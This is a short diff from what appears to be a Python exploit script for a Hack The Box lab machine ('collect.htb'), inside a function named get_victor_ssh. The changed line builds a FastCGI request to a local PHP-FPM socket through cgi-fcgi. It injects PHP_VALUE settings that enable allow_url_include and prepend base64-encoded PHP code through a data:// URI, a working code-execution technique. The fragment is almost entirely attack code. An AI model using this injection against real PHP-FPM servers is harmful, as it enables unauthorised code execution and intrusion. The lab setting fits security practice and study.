@@ -306,7 +306,7 @@ def get_victor_ssh(key_path: str, session_id: str) -> None:
         + "SERVER_NAME=developers.collect.htb "
         + "CONTENT_TYPE=application/x-www-form-urlencoded "
         + "CONTENT_LENGTH=$CONTENT_LENGTH "
-        + "PHP_VALUE=auto_prepend_file=php://input "
+        + "PHP_VALUE=" + shlex.quote("allow_url_include=1\nallow_url_fopen=1\nauto_prepend_file=data://text/plain;base64," + encoded_php) + " "
         + "/usr/bin/cgi-fcgi -bind -connect 127.0.0.1:9000 "
         + "< /tmp/pollution-fcgi.php"
     )
